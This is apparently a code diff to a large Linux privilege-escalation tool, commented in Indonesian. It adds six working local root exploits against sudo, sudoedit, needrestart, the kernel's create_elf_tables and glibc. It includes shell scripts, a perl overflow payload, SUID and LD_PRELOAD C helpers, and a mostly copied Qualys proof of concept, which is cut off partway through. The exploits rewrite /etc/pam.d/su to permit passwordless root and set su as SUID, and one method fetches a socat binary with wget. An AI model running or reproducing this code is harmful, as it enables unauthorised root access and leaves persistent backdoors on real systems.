@@ -113,6 +113,12 @@ _TMP_PATTERNS = [
     "/tmp/.m72_*",   # M72 paket nf_tables
     "/tmp/.m74_*",   # M74 CVE-2022-0492
     "/tmp/.m75_*",   # M75 CVE-2018-18955
+    "/tmp/.m76_*",   # M76 CVE-2019-14287
+    "/tmp/.m77_*",   # M77 CVE-2023-22809
+    "/tmp/.m78_*",   # M78 CVE-2019-18634
+    "/tmp/.m79_*",   # M79 CVE-2024-48990
+    "/tmp/.m80_*",   # M80 CVE-2018-14634
+    "/tmp/.m81_*",   # M81 CVE-2023-6246
     "/tmp/ovlcap",    # M67 workdir exploit 3493 (dir)
     "/tmp/.dw_*.py",  # M48 DirtyWrap script
     "/tmp/.passwd_backup",  # M9 FUSE passwd backup
@@ -4309,6 +4315,10 @@ _CVE_FIX = {
     # 18955: NVD "4.15.x-4.19.x sebelum 4.19.2"
     "CVE-2018-18955": {"mainline": (4, 20, 0),
                        "stable": {(4, 19): 2}},
+    # --- paket Tier-3 (M80): Mutagen Astronomy, fix commit
+    # da029c11e6b1 ("exec: Limit arg stack to 75% of _STK_LIM").
+    # NVD: 2.6.x/3.10.x/4.14.x; RHEL/Debian8 diverifikasi changelog.
+    "CVE-2018-14634": {"mainline": (4, 15, 0), "stable": {}},
 }
 
 # RHEL/Rocky/Alma 8.10 (4.18.0-553.N.M): (553,N,M) pertama yang berisi fix.
@@ -106840,6 +106850,984 @@ def try_cve_2018_18955():
     return False
 
 
+# --------------------------------------------------
+# TIER-3 (M76-M81): exploit penuh paket userland + kernel lama.
+# M76 CVE-2019-14287  sudo RunasList -u#-1          (sudo < 1.8.28)
+# M77 CVE-2023-22809  sudoedit EDITOR "--"          (sudo 1.8.0-1.9.12p1)
+# M78 CVE-2019-18634  sudo pwfeedback BSS overflow  (sudo 1.8.x/1.9.0-1.9.5)
+# M79 CVE-2024-48990  needrestart PYTHONPATH        (needrestart < 3.8)
+# M80 CVE-2018-14634  create_elf_tables (Qualys)    (kernel 2.6.23-4.14)
+# M81 CVE-2023-6246   glibc __vsyslog_internal      (glibc 2.36-2.38, Fedora)
+# Gate ketat: versi tak cocok -> lewati; kalau tetap dieksekusi dan
+# target terpatch -> kegagalan jujur (E2BIG / sudo menolak / tak kena).
+# --------------------------------------------------
+
+def _oldexp_sudo_ver():
+    """(maj,min,pat) dari baris pertama `sudo -V`; None kalau gagal."""
+    sudo = shutil.which("sudo")
+    if not sudo:
+        return None
+    try:
+        r = subprocess.run([sudo, "-V"], stdout=subprocess.PIPE,
+                           stderr=subprocess.STDOUT, timeout=15)
+    except (OSError, subprocess.TimeoutExpired):
+        return None
+    first = (r.stdout or b"").decode(errors="replace").splitlines()
+    if not first:
+        return None
+    m = re.search(r"(\d+)\.(\d+)\.(\d+)", first[0])
+    if not m:
+        return None
+    return (int(m.group(1)), int(m.group(2)), int(m.group(3)))
+
+
+def _oldexp_mem_avail_mb():
+    """MemAvailable dalam MB; 0 kalau gagal dibaca."""
+    try:
+        with open("/proc/meminfo") as f:
+            for line in f:
+                if line.startswith("MemAvailable:"):
+                    return int(line.split()[1]) // 1024
+    except (OSError, ValueError, IndexError):
+        pass
+    return 0
+
+
+def _oldexp_noexec(path):
+    """True kalau filesystem pemilik path bertanda noexec."""
+    ap = os.path.abspath(path)
+    best = ""
+    flags = ""
+    try:
+        with open("/proc/mounts") as f:
+            for line in f:
+                parts = line.split()
+                if len(parts) < 4:
+                    continue
+                mp = parts[1]
+                if (ap == mp or ap.startswith(mp.rstrip("/") + "/")) and \
+                        len(mp) > len(best):
+                    best, flags = mp, parts[3]
+    except OSError:
+        return False
+    return "noexec" in flags.split(",")
+
+
+# --------------------------------------------------
+# METHOD 76: CVE-2019-14287 sudo RunasList uid -1
+#   sudo < 1.8.28: `sudo -u#-1` mengubah runas jadi root. Probe polis
+#   dengan `sudo -n -u#-1 id`; kalau uid=0 -> jalankan root_cmd lewat
+#   sudo yang sama (patch pam su + tulis proof) -> su root tanpa password.
+# --------------------------------------------------
+def try_cve_2019_14287():
+    tag = "M76"
+    log("[*] M76 CVE-2019-14287 sudo RunasList -u#-1 -> root (exploit penuh)")
+    sudo = shutil.which("sudo")
+    if not sudo:
+        log("[!] M76 SKIP - sudo tak ada")
+        return False
+    ver = _oldexp_sudo_ver()
+    if ver is None:
+        log("[!] M76 SKIP - versi sudo tak terbaca (gate ketat)")
+        return False
+    log("[*] M76 sudo %d.%d.%d" % ver)
+    if ver >= (1, 8, 28):
+        log("[!] M76 SKIP - sudo %d.%d.%d >= 1.8.28 (fix CVE-2019-14287 "
+            "sudah ada)" % ver)
+        return False
+    if not _which_tool("id"):
+        log("[!] M76 SKIP - id tak ada")
+        return False
+    proof = "/tmp/.m76_proof"
+    _dirtywrap_cleanup(proof)
+    # root_cmd akan menyentuh /etc/pam.d/su -> backup dulu
+    _oldexp_backup_pam(tag)
+    try:
+        r = subprocess.run([sudo, "-n", "-u#-1", "id"],
+                           stdin=subprocess.DEVNULL,
+                           stdout=subprocess.PIPE, stderr=subprocess.STDOUT,
+                           timeout=20)
+        out = (r.stdout or b"").decode(errors="replace").strip()
+    except subprocess.TimeoutExpired:
+        out = "[timeout 20s]"
+    except OSError as e:
+        out = str(e)
+    log("    $ sudo -n -u#-1 id")
+    for line in out.splitlines():
+        log("    %s" % line)
+    if "uid=0(root)" not in out:
+        log("[-] M76 ditolak - polis butuh password / tak mengizinkan "
+            "Runas # -1 (output jujur di atas)")
+        return False
+    # probe root: jalankan root_cmd (patch pam su + proof) via sudo sama
+    root_cmd = ("sed -i 's/pam_rootok\\.so/pam_permit.so/' /etc/pam.d/su "
+                "2>/dev/null; chmod 4755 /usr/bin/su /bin/su 2>/dev/null; "
+                "id > %s 2>&1; echo M76_ROOT_OK >> %s; exit"
+                % (proof, proof))
+    try:
+        r2 = subprocess.run([sudo, "-n", "-u#-1", "/bin/sh"],
+                            input=root_cmd.encode(),
+                            stdout=subprocess.PIPE, stderr=subprocess.STDOUT,
+                            timeout=30)
+        out2 = (r2.stdout or b"").decode(errors="replace")
+        for line in out2.splitlines():
+            log("    %s" % line)
+    except (OSError, subprocess.TimeoutExpired) as e:
+        log("    root_cmd: %s" % e)
+    good, _p = _oldexp_ok("m76")
+    if good:
+        log("[+++] CVE-2019-14287 sukses - bukti uid=0(root) di "
+            "/tmp/.m76_proof")
+        auto_root_su("root")
+        return True
+    log("[-] CVE-2019-14287 gagal - probe root ada tapi root_cmd tak "
+        "menghasilkan bukti")
+    return False
+
+
+# Sumber shell M77: EDITOR berisi "--" -> argumen ekstra sudoedit ->
+# salinan /etc/pam.d/su ikut diedit -> pam_rootok -> pam_permit.
+M77_SH = r'''#!/bin/sh
+# CVE-2023-22809 - sudoedit memecah EDITOR pada "--" pertama; file setelah
+# "--" ikut diedit walau tak ada di polis sudoers.
+set -u
+RC=$(cat)
+PROOF=/tmp/.m77_proof
+SUDO=$(command -v sudo || true)
+[ -n "$SUDO" ] || { echo "[!] M77 SKIP - sudo tak ada"; exit 0; }
+command -v sudoedit >/dev/null 2>&1 || command -v sudo >/dev/null 2>&1 || {
+    echo "[!] M77 SKIP - sudoedit tak ada"; exit 0; }
+VER=$("$SUDO" -V 2>/dev/null | sed -n '1s/[^0-9]*\([0-9][0-9.]*[0-9]\).*/\1/p')
+P=$("$SUDO" -V 2>/dev/null | sed -n '1s/.*p\([0-9][0-9]*\).*/\1/p')
+echo "[*] M77 sudo versi: ${VER:-?}p${P:-0}"
+if [ -n "$VER" ]; then
+  if awk -v v="$VER" -v p="${P:-0}" 'BEGIN{
+      n=split(v,a,"."); maj=a[1]+0; min=a[2]+0; pat=a[3]+0; pp=p+0;
+      if (maj>1 || (maj==1 && min>9) ||
+          (maj==1 && min==9 && (pat>12 || (pat==12 && pp>=2)))) exit 0;
+      exit 1}'; then
+    echo "[!] M77 SKIP - sudo $VER (>=1.9.12p2) sudah memuat fix CVE-2023-22809"
+    exit 0
+  fi
+fi
+ED="$(pwd)/m77_ed.sh"
+cat > "$ED" <<'EDEOF'
+#!/bin/sh
+# argumen: salinan temp file (termasuk /etc/pam.d/su), mungkin "--", file asli
+for a in "$@"; do
+  case "$a" in
+    */pam.d/*)
+      sed 's/pam_rootok\.so/pam_permit.so/' "$a" > /tmp/.m77_tmp.$$ 2>/dev/null \
+        && cat /tmp/.m77_tmp.$$ > "$a"
+      rm -f /tmp/.m77_tmp.$$
+      ;;
+  esac
+done
+exit 0
+EDEOF
+chmod 700 "$ED"
+for F in /etc/motd /etc/hosts /etc/issue /etc/hostname /etc/legal /etc/issue.net; do
+  [ -e "$F" ] || continue
+  echo "[*] M77 coba EDITOR='--' sudoedit $F"
+  ERR=$(EDITOR="$ED --" sudoedit "$F" </dev/null 2>&1)
+  echo "    ${ERR:-ok}"
+  if grep -q 'pam_permit.so' /etc/pam.d/su 2>/dev/null; then
+    echo "[++] M77 /etc/pam.d/su terpatch lewat sudoedit $F"
+    printf '%s\n' "$RC" | su - root
+    break
+  fi
+done
+if grep -q 'uid=0(root)' "$PROOF" 2>/dev/null; then
+  echo "[++] M77 bukti root OK"
+else
+  echo "[-] M77 gagal - sudoedit ditolak / sudo terpatch / polis tak mengizinkan"
+fi
+exit 0
+'''
+
+
+def try_cve_2023_22809():
+    tag = "M77"
+    log("[*] M77 CVE-2023-22809 sudoedit EDITOR -- -> patch pam su -> root")
+    if not (shutil.which("sudo") or shutil.which("sudoedit")):
+        log("[!] M77 SKIP - sudo/sudoedit tak ada")
+        return False
+    # exploit menyentuh /etc/pam.d/su (via salinan sudoedit) -> backup dulu
+    _oldexp_backup_pam(tag)
+    ran, out = _ovl_sh_run("M77", M77_SH, timeout=180)
+    if not ran:
+        log("[-] M77 build/exploit gagal: %s" % out[-400:])
+        return False
+    _oldexp_show(out, n=25)
+    good, _p = _oldexp_ok("m77")
+    if good:
+        log("[+++] CVE-2023-22809 sukses - bukti uid=0(root) di "
+            "/tmp/.m77_proof")
+        auto_root_su("root")
+        return True
+    log("[-] CVE-2023-22809 gagal (output jujur di atas)")
+    return False
+# --------------------------------------------------
+# METHOD 78: CVE-2019-18634 sudo pwfeedback BSS overflow
+#   Pola Plazmaz (self-contained.sh): socat pty + payload perl sebagai
+#   "password" -> overflow menyalakan flag TGP_ASKPASS -> sudo menjalankan
+#   SUDO_ASKPASS (/tmp/.m78_pipe) sebagai root -> file jadi SUID -> kita
+#   eksekusi dengan root_cmd stdin. pwfeedback mati -> gagal jujur.
+# --------------------------------------------------
+M78_SH = r'''#!/bin/sh
+# CVE-2019-18634 - sudo pwfeedback buffer overflow (Plazmaz, diadaptasi:
+# shell SUID diganti sh yang membaca root_cmd dari stdin).
+set -u
+RC=$(cat)
+PROOF=/tmp/.m78_proof
+SUDO=$(command -v sudo || true)
+[ -n "$SUDO" ] || { echo "[!] M78 SKIP - sudo tak ada"; exit 0; }
+command -v perl >/dev/null || { echo "[!] M78 SKIP - perl tak ada"; exit 0; }
+CC=$(command -v cc || command -v gcc || true)
+[ -n "$CC" ] || { echo "[!] M78 SKIP - compiler tak ada"; exit 0; }
+VER=$("$SUDO" -V 2>/dev/null | sed -n '1s/[^0-9]*\([0-9][0-9.]*[0-9]\).*/\1/p')
+echo "[*] M78 sudo versi: ${VER:-?}"
+if [ -n "$VER" ]; then
+  if awk -v v="$VER" 'BEGIN{
+      n=split(v,a,"."); maj=a[1]+0; min=a[2]+0; pat=a[3]+0;
+      if (maj==1 && (min==8 || (min==9 && pat<=5))) exit 1;
+      exit 0}'; then
+    echo "[!] M78 SKIP - sudo $VER di luar rentang terdampak (1.8.0-1.8.31 / 1.9.0-1.9.5)"
+    exit 0
+  fi
+fi
+SOCAT=$(command -v socat || true)
+if [ -z "$SOCAT" ]; then
+  command -v wget >/dev/null || {
+    echo "[!] M78 SKIP - socat tak ada dan wget tak ada"; exit 0; }
+  echo "[*] M78 unduh socat statis (butuh jaringan)..."
+  wget -q -T 15 -O ./socat \
+    https://raw.githubusercontent.com/andrew-d/static-binaries/master/binaries/linux/x86_64/socat \
+    || { echo "[!] M78 SKIP - socat tak ada & unduh gagal (offline?)"; exit 0; }
+  chmod +x ./socat
+  SOCAT=./socat
+fi
+cat > xpl.pl <<'EOF'
+$buf_sz = 256;
+$askpass_sz = 32;
+$signo_sz = 4*65;
+$tgetpass_flag = "\x04\x00\x00\x00" . ("\x00"x24);
+print("\x00\x15"x($buf_sz+$askpass_sz) .
+     ("\x00\x15"x$signo_sz) .
+     ($tgetpass_flag) . "\x37\x98\x01\x00\x35\x98\x01\x00\x35\x98\x01\x00\xff\xff\xff\xff\x35\x98\x01\x00\x00\x00\x00\x00".
+     "\x00\x00\x00\x00\x00\x15"x104 . "\n");
+EOF
+cat > exec.c <<'EOF'
+#include <sys/types.h>
+#include <sys/stat.h>
+#include <fcntl.h>
+#include <stdlib.h>
+#include <unistd.h>
+
+int main(void)
+{
+        int fd = open("/proc/self/exe", O_RDONLY);
+        struct stat st;
+        fstat(fd, &st);
+        if (st.st_uid != 0)
+        {
+                fchown(fd, 0, st.st_gid);
+                fchmod(fd, S_ISUID|S_IRUSR|S_IWUSR|S_IXUSR|S_IXGRP);
+        }
+        else
+        {
+                char *av[] = {"/bin/sh", 0};
+                setuid(0);
+                setgid(0);
+                execve("/bin/sh", av, (char *const *)0);
+        }
+        return 0;
+}
+EOF
+$CC -w -o /tmp/.m78_pipe exec.c || {
+  echo "[!] M78 compile exec.c gagal"; exit 0; }
+cleanup() {
+  [ -n "${SOCPID:-}" ] && kill "$SOCPID" 2>/dev/null
+  rm -f /tmp/.m78_pty /tmp/.m78_pipe xpl.pl exec.c
+}
+trap cleanup EXIT INT TERM
+"$SOCAT" pty,link=/tmp/.m78_pty,waitslave exec:"perl xpl.pl" \
+  >/dev/null 2>&1 &
+SOCPID=$!
+sleep 1
+export SUDO_ASKPASS=/tmp/.m78_pipe
+echo "[*] M78 attempt 1: sudo -S (payload sebagai password) -> root_cmd"
+timeout 40 sudo -k -S /bin/sh -c "$RC" < /tmp/.m78_pty 2>&1 | sed 's/^/    /'
+if grep -q 'uid=0(root)' "$PROOF" 2>/dev/null; then
+  echo "[++] M78 bukti dari jalur sudo langsung"
+  exit 0
+fi
+echo "[*] M78 attempt 2: /tmp/.m78_pipe SUID -> root_cmd"
+if [ -f /tmp/.m78_pipe ]; then
+  PUID=$(stat -c %u /tmp/.m78_pipe 2>/dev/null || echo 1)
+  if [ "$PUID" = "0" ]; then
+    printf '%s\n' "$RC" | /tmp/.m78_pipe 2>/dev/null
+  else
+    echo "    pipe masih milik uid $PUID (askpass tak terpanggil / overflow tak kena)"
+  fi
+fi
+if grep -q 'uid=0(root)' "$PROOF" 2>/dev/null; then
+  echo "[++] M78 bukti via pipe SUID"
+else
+  echo "[-] M78 gagal - pwfeedback mungkin nonaktif / sudo terpatch / overflow tak kena"
+fi
+exit 0
+'''
+
+
+def try_cve_2019_18634():
+    tag = "M78"
+    log("[*] M78 CVE-2019-18634 sudo pwfeedback BSS overflow -> root")
+    if not shutil.which("sudo"):
+        log("[!] M78 SKIP - sudo tak ada")
+        return False
+    ver = _oldexp_sudo_ver()
+    if ver is None:
+        log("[!] M78 SKIP - versi sudo tak terbaca (gate ketat)")
+        return False
+    log("[*] M78 sudo %d.%d.%d" % ver)
+    if not (ver[0] == 1 and (ver[1] == 8 or (ver[1] == 9 and ver[2] <= 5))):
+        log("[!] M78 SKIP - sudo %d.%d.%d di luar rentang terdampak "
+            "(1.8.0-1.8.31 / 1.9.0-1.9.5)" % ver)
+        return False
+    # root_cmd menyentuh /etc/pam.d/su -> backup dulu
+    _oldexp_backup_pam(tag)
+    ran, out = _ovl_sh_run("M78", M78_SH, timeout=180)
+    if not ran:
+        log("[-] M78 build/exploit gagal: %s" % out[-400:])
+        return False
+    _oldexp_show(out, n=25)
+    good, _p = _oldexp_ok("m78")
+    if good:
+        log("[+++] CVE-2019-18634 sukses - bukti uid=0(root) di "
+            "/tmp/.m78_proof")
+        auto_root_su("root")
+        return True
+    log("[-] CVE-2019-18634 gagal (pwfeedback nonaktif / sudo terpatch)")
+    return False
+
+
+# --------------------------------------------------
+# METHOD 79: CVE-2024-48990 needrestart PYTHONPATH
+#   Tanam proses python dengan PYTHONPATH berisi importlib/__init__.so
+#   (konstruktor = root_cmd). needrestart (root, saat apt/unattended-
+#   upgrades) mengekstrak PYTHONPATH dari /proc/pid/environ lalu menjalankan
+#   python -> konstruktor jalan sebagai root -> proof uid=0. Jendela trigger
+#   tidak dijamin; kalau tak kena dalam 600s -> gagal jujur.
+# --------------------------------------------------
+M79_SH = r'''#!/bin/sh
+# CVE-2024-48990 - needrestart menjalankan python dengan PYTHONPATH milik
+# proses yang dipindai -> importlib/__init__.so kita dieksekusi sebagai root.
+set -u
+RC=$(cat)
+PROOF=/tmp/.m79_proof
+NR=$(command -v needrestart || true)
+[ -n "$NR" ] || NR=/usr/sbin/needrestart
+[ -x "$NR" ] || { echo "[!] M79 SKIP - needrestart tak ada"; exit 0; }
+PY=$(command -v python3 || true)
+[ -n "$PY" ] || { echo "[!] M79 SKIP - python3 tak ada"; exit 0; }
+command -v gcc >/dev/null || { echo "[!] M79 SKIP - gcc tak ada"; exit 0; }
+PYR=$(readlink -f "$PY" 2>/dev/null || echo "$PY")
+case "$PYR" in
+  /usr/bin/python*|/usr/local/bin/python*) ;;
+  *) echo "[!] M79 SKIP - python3 ($PYR) di luar regex needrestart"; exit 0;;
+esac
+V=$("$NR" --version 2>/dev/null | head -n1)
+[ -n "$V" ] || V=$("$NR" -V 2>/dev/null | head -n1)
+[ -n "$V" ] || V=$(dpkg-query -W -f='${Version}' needrestart 2>/dev/null)
+[ -n "$V" ] || V=$(rpm -q --qf '%{VERSION}' needrestart 2>/dev/null)
+NUM=$(printf '%s' "$V" | sed -n 's/[^0-9]*\([0-9][0-9]*\)\.\([0-9][0-9]*\).*/\1.\2/p')
+[ -n "$NUM" ] || { echo "[!] M79 SKIP - versi needrestart tak terbaca: ${V:-?}"; exit 0; }
+echo "[*] M79 needrestart $NUM ($V)"
+MAJ=${NUM%%.*}
+MIN=${NUM##*.}
+if [ "$MAJ" -gt 3 ] || { [ "$MAJ" -eq 3 ] && [ "$MIN" -ge 8 ]; }; then
+  echo "[!] M79 SKIP - needrestart $NUM >= 3.8 (fix CVE-2024-48990 sudah ada)"
+  exit 0
+fi
+CONF=/etc/needrestart/needrestart.conf
+if [ -r "$CONF" ] && grep -Eq '^[[:space:]]*\$nrconf\{interpscan\}[[:space:]]*=[[:space:]]*0' "$CONF"; then
+  echo "[!] M79 SKIP - \$nrconf{interpscan} = 0 (interpscan dimatikan)"
+  exit 0
+fi
+printf '%s\n' "$RC" > /tmp/.m79_rc.sh || exit 0
+chmod 700 /tmp/.m79_rc.sh
+PP="$(pwd)/ppdir"
+rm -rf "$PP"
+mkdir -p "$PP/importlib" || exit 0
+cat > m79_il.c <<'CEOF'
+#include <unistd.h>
+static void __attribute__((constructor)) _m79_init(void) {
+    if (geteuid() != 0)
+        return;
+    setuid(0);
+    setgid(0);
+    execl("/bin/sh", "sh", "/tmp/.m79_rc.sh", (char *)0);
+}
+CEOF
+gcc -shared -fPIC -O2 -w -o "$PP/importlib/__init__.so" m79_il.c || {
+  echo "[!] M79 compile importlib/__init__.so gagal"; exit 0; }
+PYTHONPATH="$PP" "$PY" -c 'import time; time.sleep(1200)' \
+  >/dev/null 2>&1 &
+PLANT=$!
+echo "$PLANT" > /tmp/.m79_plant.pid
+sleep 2
+if ! kill -0 "$PLANT" 2>/dev/null; then
+  echo "[!] M79 - plant python mati saat startup (importlib gagal dimuat)"
+  rm -f /tmp/.m79_rc.sh /tmp/.m79_plant.pid
+  exit 0
+fi
+echo "[*] M79 plant pid $PLANT (PYTHONPATH=$PP) - tunggu needrestart scan, maks 600s"
+i=0
+while [ "$i" -lt 120 ]; do
+  grep -q 'uid=0(root)' "$PROOF" 2>/dev/null && break
+  kill -0 "$PLANT" 2>/dev/null || break
+  sleep 5
+  i=$((i+1))
+done
+kill "$PLANT" 2>/dev/null
+rm -f /tmp/.m79_plant.pid /tmp/.m79_rc.sh
+if grep -q 'uid=0(root)' "$PROOF" 2>/dev/null; then
+  echo "[++] M79 bukti root OK (needrestart kena PYTHONPATH)"
+else
+  echo "[-] M79 gagal - needrestart tak jalan dalam 600s (unattended-upgrades belum picu)"
+fi
+exit 0
+'''
+
+
+def try_cve_2024_48990():
+    tag = "M79"
+    log("[*] M79 CVE-2024-48990 needrestart PYTHONPATH -> importlib/.so "
+        "-> root")
+    if not shutil.which("needrestart") and \
+            not os.path.exists("/usr/sbin/needrestart"):
+        log("[!] M79 SKIP - needrestart tak ada")
+        return False
+    # root_cmd menyentuh /etc/pam.d/su -> backup dulu
+    _oldexp_backup_pam(tag)
+    ran, out = _ovl_sh_run("M79", M79_SH, timeout=660)
+    if not ran:
+        log("[-] M79 build/exploit gagal: %s" % out[-400:])
+        return False
+    _oldexp_show(out, n=25)
+    good, _p = _oldexp_ok("m79")
+    if good:
+        log("[+++] CVE-2024-48990 sukses - bukti uid=0(root) di "
+            "/tmp/.m79_proof")
+        auto_root_su("root")
+        return True
+    log("[-] CVE-2024-48990 gagal (needrestart tak picu / interpscan beda)")
+    return False
+# --------------------------------------------------
+# METHOD 80: CVE-2018-14634 Mutagen Astronomy (Qualys)
+#   poc-exploit.c Qualys (GPLv2) diadaptasi:
+#   - LLP diganti path .so kita (16 char seperti aslinya -> matematika
+#     buffer identik) -> LD_PRELOAD memuat konstruktor root_cmd;
+#   - protect_argv[0] diganti path binary SUID absolut (bukan ./poc-suidbin);
+#   - kernel tanpa fix da029c11e6b1 -> execve su dengan env raksasa ->
+#     auxv korup -> .so dimuat sebagai root -> sh membaca root_cmd stdin.
+#   Kernel sudah fix -> E2BIG (aman, gagal jujur). RAM ~32 GiB wajib.
+# --------------------------------------------------
+M80_SO_C = r'''#include <unistd.h>
+static void __attribute__((constructor)) _m80_init(void) {
+    char *av[] = {"/bin/sh", 0};
+    setuid(0);
+    setgid(0);
+    execve("/bin/sh", av, (char *const *)0);
+}
+'''
+
+M80_C = r'''/*
+ * poc-exploit.c for CVE-2018-14634
+ * Copyright (C) 2018 Qualys, Inc.
+ *
+ * This program is free software: you can redistribute it and/or modify
+ * it under the terms of the GNU General Public License as published by
+ * the Free Software Foundation, either version 3 of the License, or
+ * (at your option) any later version.
+ *
+ * This program is distributed in the hope that it will be useful,
+ * but WITHOUT ANY WARRANTY; without even the implied warranty of
+ * MERCHANTABILITY or FITNESS FOR A PARTICULAR PURPOSE.  See the
+ * GNU General Public License for more details.
+ *
+ * You should have received a copy of the GNU General Public License
+ * along with this program.  If not, see <http://www.gnu.org/licenses/>.
+ */
+
+#include <limits.h>
+#include <paths.h>
+#include <stdint.h>
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include <sys/mman.h>
+#include <sys/resource.h>
+#include <sys/stat.h>
+#include <sys/time.h>
+#include <sys/types.h>
+#include <unistd.h>
+
+#define MAPCOUNT_ELF_CORE_MARGIN        (5)
+#define DEFAULT_MAX_MAP_COUNT   (USHRT_MAX - MAPCOUNT_ELF_CORE_MARGIN)
+
+#define PAGESZ ((size_t)4096)
+#define MAX_ARG_STRLEN ((size_t)128 << 10)
+#define MAX_ARG_STRINGS ((size_t)0x7FFFFFFF)
+
+#define die() do { \
+    fprintf(stderr, "died in %s: %u\n", __func__, __LINE__); \
+    exit(EXIT_FAILURE); \
+} while (0)
+
+int
+main(void)
+{
+    if (sizeof(size_t) != sizeof(uint64_t)) die();
+    const size_t alpha = 512;
+    const size_t sprand = 8192;
+    const size_t beta = (size_t)9 << 10;
+    const size_t items = (size_t)1 << 31;
+    const size_t offset = items * sizeof(uintptr_t);
+
+    #define LLP "LD_LIBRARY_PATH=."
+    static char preload_env[MAX_ARG_STRLEN];
+  {
+    char * const sp = stpcpy(preload_env, "LD_PRELOAD=");
+    char * cp = preload_env + sizeof(preload_env);
+    size_t n;
+    for (n = 1; n <= (size_t)(cp - sp) / sizeof(LLP); n++) {
+        size_t i;
+        for (i = n; i; i--) {
+            *--cp = (n == 1) ? '\0' : (i == n) ? ':' : '0';
+            cp -= sizeof(LLP)-1;
+            memcpy(cp, LLP, sizeof(LLP)-1);
+        }
+    }
+    memset(sp, ':', (size_t)(cp - sp));
+    if (memchr(preload_env, '\0', sizeof(preload_env)) !=
+                    preload_env + sizeof(preload_env)-1) die();
+  }
+    const char * const protect_envp[] = {
+        preload_env,
+    };
+    const size_t protect_envc = sizeof(protect_envp) / sizeof(protect_envp[0]);
+    size_t _protect_envsz = 0;
+  {
+    size_t i;
+    for (i = 0; i < protect_envc; i++) {
+        _protect_envsz += strlen(protect_envp[i]) + 1;
+    }
+  }
+    const size_t protect_envsz = _protect_envsz;
+
+    const size_t scratch_envsz = 1 << 20;
+    const size_t scratch_envc = scratch_envsz / MAX_ARG_STRLEN;
+    if (scratch_envsz % MAX_ARG_STRLEN) die();
+    static char scratch_env[MAX_ARG_STRLEN];
+    memset(scratch_env, ' ', sizeof(scratch_env)-1);
+
+    const size_t onebyte_envsz = 256 << 10;
+    const size_t onebyte_envc = onebyte_envsz / 1;
+
+    const size_t padding_envsz = offset + alpha;
+    /***/ size_t padding_env_rem = padding_envsz % MAX_ARG_STRLEN;
+    const size_t padding_envc = padding_envsz / MAX_ARG_STRLEN + !!padding_env_rem;
+    static char padding_env[MAX_ARG_STRLEN];
+    memset(padding_env, ' ', sizeof(padding_env)-1);
+    static char padding_env1[MAX_ARG_STRLEN];
+    if (padding_env_rem) memset(padding_env1, ' ', padding_env_rem-1);
+
+    const size_t envc = protect_envc + scratch_envc + onebyte_envc + padding_envc;
+    if (envc > MAX_ARG_STRINGS) die();
+
+    const size_t argc = items - (1 + 1 + envc + 1);
+    if (argc > MAX_ARG_STRINGS) die();
+
+    const char * const protect_argv[] = {
+        "./poc-suidbin",
+    };
+    const size_t protect_argc = sizeof(protect_argv) / sizeof(protect_argv[0]);
+    if (protect_argc >= argc) die();
+    size_t _protect_argsz = 0;
+  {
+    size_t i;
+    for (i = 0; i < protect_argc; i++) {
+        _protect_argsz += strlen(protect_argv[i]) + 1;
+    }
+  }
+    const size_t protect_argsz = _protect_argsz;
+
+    const size_t padding_argc = argc - protect_argc;
+    const size_t padding_argsz = (offset - beta) - (alpha + sprand / 2 +
+                   protect_argsz + protect_envsz + scratch_envsz + onebyte_envsz / 2);
+    const size_t padding_arg_len = padding_argsz / padding_argc;
+    /***/ size_t padding_arg_rem = padding_argsz % padding_argc;
+    if (padding_arg_len >= MAX_ARG_STRLEN) die();
+    if (padding_arg_len < 1) die();
+    static char padding_arg[MAX_ARG_STRLEN];
+    memset(padding_arg, ' ', padding_arg_len-1);
+    static char padding_arg1[MAX_ARG_STRLEN];
+    memset(padding_arg1, ' ', padding_arg_len);
+
+    const char ** const envp = calloc(envc + 1, sizeof(char *));
+    if (!envp) die();
+  {
+    size_t envi = 0;
+    size_t i;
+    for (i = 0; i < protect_envc; i++) {
+        envp[envi++] = protect_envp[i];
+    }
+    for (i = 0; i < scratch_envc; i++) {
+        envp[envi++] = scratch_env;
+    }
+    for (i = 0; i < onebyte_envc; i++) {
+        envp[envi++] = "";
+    }
+    for (i = 0; i < padding_envc; i++) {
+        if (padding_env_rem) {
+            envp[envi++] = padding_env1;
+            padding_env_rem = 0;
+        } else {
+            envp[envi++] = padding_env;
+        }
+    }
+    if (envi != envc) die();
+    if (envp[envc] != NULL) die();
+    if (padding_env_rem) die();
+  }
+
+    const size_t filemap_size = ((padding_argc - padding_arg_rem) * sizeof(char *) / (DEFAULT_MAX_MAP_COUNT / 2) + PAGESZ-1) & ~(PAGESZ-1);
+    const size_t filemap_nptr = filemap_size / sizeof(char *);
+    char filemap_name[] = _PATH_TMP "argv.XXXXXX";
+    const int filemap_fd = mkstemp(filemap_name);
+    if (filemap_fd <= -1) die();
+    if (unlink(filemap_name)) die();
+  {
+    size_t i;
+    for (i = 0; i < filemap_nptr; i++) {
+        const char * const ptr = padding_arg;
+        if (write(filemap_fd, &ptr, sizeof(ptr)) != (ssize_t)sizeof(ptr)) die();
+    }
+  }
+  {
+    struct stat st;
+    if (fstat(filemap_fd, &st)) die();
+    if ((size_t)st.st_size != filemap_size) die();
+  }
+
+    const char ** const argv = mmap(NULL, (argc + 1) * sizeof(char *), PROT_READ, MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+    if (argv == MAP_FAILED) die();
+    if (protect_argc > PAGESZ / sizeof(char *)) die();
+    if (mmap(argv, PAGESZ, PROT_READ | PROT_WRITE, MAP_FIXED | MAP_PRIVATE | MAP_ANONYMOUS, -1, 0) != argv) die();
+  {
+    size_t argi = 0;
+  {
+    size_t i;
+    for (i = 0; i < protect_argc; i++) {
+        argv[argi++] = protect_argv[i];
+    }
+  }
+  {
+    size_t n = padding_argc;
+    while (n) {
+        void * const argp = &argv[argi];
+        if (((uintptr_t)argp & (PAGESZ-1)) == 0) {
+            if (padding_arg_rem || n < filemap_nptr) {
+                if (mmap(argp, PAGESZ, PROT_READ | PROT_WRITE, MAP_FIXED | MAP_PRIVATE | MAP_ANONYMOUS, -1, 0) != argp) die();
+            } else {
+                if (mmap(argp, filemap_size, PROT_READ, MAP_FIXED | MAP_PRIVATE, filemap_fd, 0) != argp) die();
+                argi += filemap_nptr;
+                n -= filemap_nptr;
+                continue;
+            }
+        }
+        if (padding_arg_rem) {
+            argv[argi++] = padding_arg1;
+            padding_arg_rem--;
+        } else {
+            argv[argi++] = padding_arg;
+        }
+        n--;
+    }
+  }
+    if (argi != argc) die();
+    if (argv[argc] != NULL) die();
+    if (padding_arg_rem) die();
+  }
+
+  {
+    static const struct rlimit stack_limit = {
